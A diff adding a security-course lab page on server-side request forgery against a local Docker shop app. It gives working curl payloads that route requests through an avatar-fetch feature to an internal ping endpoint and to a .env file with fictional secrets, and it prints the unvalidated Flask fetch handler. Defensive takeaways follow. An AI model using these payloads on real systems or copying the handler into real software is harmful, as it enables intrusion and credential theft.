@@ -1,0 +1,97 @@
+---
+title: "Lab 2: SSRF"
+kind: lab
+difficulty: intermediate
+minutes: 35
+sidebar:
+  order: 102
+---
+import LabMeta from '@components/LabMeta.astro';
+import LabScope from '@components/LabScope.astro';
+import Hint from '@components/Hint.astro';
+import Solution from '@components/Solution.astro';
+import Defensive from '@components/Defensive.astro';
+import CompleteButton from '@components/CompleteButton.astro';
+
+<LabMeta env="docker" compose="labs/04-web-attacks/acme-shop/docker-compose.yml" />
+<LabScope />
+
+## Setup
+
+Reuse the Acme Lab Shop container from Lab 1 (`docker compose up -d` in `labs/04-web-attacks/acme-shop/` if it is not already running). This lab uses the `/fetch-avatar?url=` feature, which is meant to let a user supply a link to an avatar image.
+
+## Objective
+
+Use the avatar-fetching feature to make the **server** reach an endpoint that is not meant to be reachable from outside, and to read a file it was never supposed to serve to the public.
+
+## Walkthrough
+
+1. First, confirm `/internal/ping` exists but is not linked from anywhere in the site, and that `robots.txt` even asks crawlers to stay out of `/internal/`.
+2. Try reaching it directly: `curl http://127.0.0.1:5001/internal/ping?host=127.0.0.1`. (This works directly too, because this lab's container has no network boundary between "outside" and "internal" to demonstrate against. In a real deployment, `/internal/ping` would typically sit on a private network the public internet cannot reach at all, and the point of this lab is the technique that bypasses exactly that kind of boundary.)
+3. Now reach the same endpoint indirectly, through the avatar feature: build a URL parameter that points `fetch-avatar` at `http://127.0.0.1:5000/internal/ping?host=127.0.0.1` (note: inside the container the app listens on port 5000; from your machine you reach it on 5001, but the server's own requests to itself use its own internal port).
+4. Use the same technique to fetch `/.env` through the avatar feature instead of directly.
+5. Think about what `url=` could reach that you could not have requested yourself in a real deployment: a cloud metadata address, an internal admin panel, a database's HTTP management interface.
+
+## Hints
+
+<Hint n={1}>URL-encode the nested URL's own query string (`?` becomes `%3F`) so the outer request parses correctly.</Hint>
+<Hint n={2}>The server fetches whatever you give it with no restriction on the host or scheme at all.</Hint>
+<Hint n={3}>The response you get back from `/fetch-avatar` is exactly what the internal endpoint returned, byte for byte.</Hint>
+
+## Solution
+
+<Solution>
+
+```bash
+curl -s "http://127.0.0.1:5001/fetch-avatar?url=http://127.0.0.1:5000/internal/ping%3Fhost=127.0.0.1"
+```
+
+```text
+PING 127.0.0.1 (127.0.0.1) 56(84) bytes of data.
+64 bytes from 127.0.0.1: icmp_seq=1 ttl=64 time=0.179 ms
+
+--- 127.0.0.1 ping statistics ---
+1 packets transmitted, 1 received, 0% packet loss, time 0ms
+rtt min/avg/max/mdev = 0.179/0.179/0.179/0.000 ms
+```
+
+And the leftover environment file, fetched the same indirect way:
+
+```bash
+curl -s "http://127.0.0.1:5001/fetch-avatar?url=http://127.0.0.1:5000/.env"
+```
+
+```text
+# FICTIONAL training data, not a real credential
+DATABASE_URL=sqlite:///shop.db
+JWT_SECRET=acme2024
+ADMIN_RESET_TOKEN=reset-me-2024
+```
+
+The server made both requests **on your behalf**, from inside its own network position, and simply relayed back whatever it got. In this lab the internal endpoint happens to also be reachable directly, which makes the technique easy to see; in a real deployment the entire point of SSRF is that the attacker's browser *cannot* reach `127.0.0.1:5000` or a cloud metadata address directly, only the server can, and `fetch-avatar` becomes the attacker's only path in. Looking at the code:
+
+```python
+@app.route("/fetch-avatar")
+def fetch_avatar():
+    url = request.args.get("url", "")
+    ...
+    with urllib.request.urlopen(url, timeout=2) as r:
+        return r.read(), 200, {"Content-Type": r.headers.get("Content-Type", "text/plain")}
+```
+
+There is no check on the host, scheme, or destination at all. Any URL the visitor supplies is fetched exactly as given.
+
+</Solution>
+
+## Defensive takeaways
+
+<Defensive>
+
+- Validate the destination against an **allowlist** of exact, expected hosts, resolved and checked after following any redirects, never a blocklist of "bad" addresses.
+- If a feature only ever needs to fetch images from a small set of known providers, enforce that explicitly rather than accepting an arbitrary URL.
+- Place genuinely internal services on a network the application server itself cannot reach either, where that is feasible, so an SSRF in the app has nothing reachable to abuse.
+- Treat any server-side "fetch a URL" feature (webhooks, avatar URLs, link previews, PDF generators that load remote resources) as a place SSRF needs to be explicitly ruled out, not assumed safe.
+
+</Defensive>
+
+<CompleteButton label="Mark lab complete" />
